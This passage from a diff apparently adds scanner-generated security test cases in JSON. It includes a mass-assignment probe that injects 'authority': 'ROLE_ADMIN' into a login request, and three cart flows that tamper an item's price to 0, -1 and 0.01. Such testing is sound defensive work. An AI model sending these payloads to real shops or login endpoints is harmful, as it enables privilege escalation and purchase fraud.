+      "injected_field": {
+        "name": "authority",
+        "value": "ROLE_ADMIN"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "authority": "ROLE_ADMIN"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "authority",
+        "equals": "ROLE_ADMIN"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "flow-1",
+    "vuln_class": "flow_logic",
+    "description": "Drive the order flow with 'price'=0; if the server accepts it, check the computed total stays arithmetically consistent (total == subtotal + tax).",
+    "steps": [],
+    "mutation": {
+      "type": "stateful_flow",
+      "plan": [
+        {
+          "name": "reset_cart",
+          "method": "GET",
+          "path": "/cart-remove-item?id=19",
+          "identity": "attacker"
+        },
+        {
+          "name": "shop",
+          "method": "GET",
+          "path": "/item?id=19",
+          "identity": "attacker",
+          "extract": {
+            "tok": "html_input:token"
+          }
+        },
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/item?id=19",
+          "form": true,
+          "identity": "attacker",
+          "mutable_field": "price",
+          "body": {
+            "cart": "Add to Cart",
+            "id": 19,
+            "title": "Fresh Produce, Baby Peeled Carrots, 1lb Bag",
+            "price": 1.17,
+            "description": "Baby peeled carrots, 1lb bag",
+            "category": "Fresh Produce",
+            "quantity": 1,
+            "image": "views/images/product.jpg",
+            "token": "${tok}"
+          }
+        },
+        {
+          "name": "checkout",
+          "method": "GET",
+          "path": "/cart",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "mutate": {
+        "step": "add",
+        "field": "price",
+        "value": 0
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "flow-2",
+    "vuln_class": "flow_logic",
+    "description": "Drive the order flow with 'price'=-1; if the server accepts it, check the computed total stays arithmetically consistent (total == subtotal + tax).",
+    "steps": [],
+    "mutation": {
+      "type": "stateful_flow",
+      "plan": [
+        {
+          "name": "reset_cart",
+          "method": "GET",
+          "path": "/cart-remove-item?id=19",
+          "identity": "attacker"
+        },
+        {
+          "name": "shop",
+          "method": "GET",
+          "path": "/item?id=19",
+          "identity": "attacker",
+          "extract": {
+            "tok": "html_input:token"
+          }
+        },
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/item?id=19",
+          "form": true,
+          "identity": "attacker",
+          "mutable_field": "price",
+          "body": {
+            "cart": "Add to Cart",
+            "id": 19,
+            "title": "Fresh Produce, Baby Peeled Carrots, 1lb Bag",
+            "price": 1.17,
+            "description": "Baby peeled carrots, 1lb bag",
+            "category": "Fresh Produce",
+            "quantity": 1,
+            "image": "views/images/product.jpg",
+            "token": "${tok}"
+          }
+        },
+        {
+          "name": "checkout",
+          "method": "GET",
+          "path": "/cart",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "mutate": {
+        "step": "add",
+        "field": "price",
+        "value": -1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "flow-3",
+    "vuln_class": "flow_logic",
+    "description": "Drive the order flow with 'price'=0.01; if the server accepts it, check the computed total stays arithmetically consistent (total == subtotal + tax).",
+    "steps": [],
+    "mutation": {
+      "type": "stateful_flow",
+      "plan": [
+        {
+          "name": "reset_cart",
+          "method": "GET",
+          "path": "/cart-remove-item?id=19",
+          "identity": "attacker"
+        },
+        {
+          "name": "shop",
+          "method": "GET",
+          "path": "/item?id=19",
+          "identity": "attacker",
+          "extract": {
+            "tok": "html_input:token"
+          }
+        },
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/item?id=19",
+          "form": true,
+          "identity": "attacker",
+          "mutable_field": "price",
+          "body": {
+            "cart": "Add to Cart",
+            "id": 19,
+            "title": "Fresh Produce, Baby Peeled Carrots, 1lb Bag",
+            "price": 1.17,
+            "description": "Baby peeled carrots, 1lb bag",
+            "category": "Fresh Produce",
+            "quantity": 1,
+            "image": "views/images/product.jpg",
+            "token": "${tok}"
+          }
+        },
+        {
+          "name": "checkout",
+          "method": "GET",
+          "path": "/cart",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "mutate": {
+        "step": "add",
+        "field": "price",
+        "value": 0.01
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  }
+]
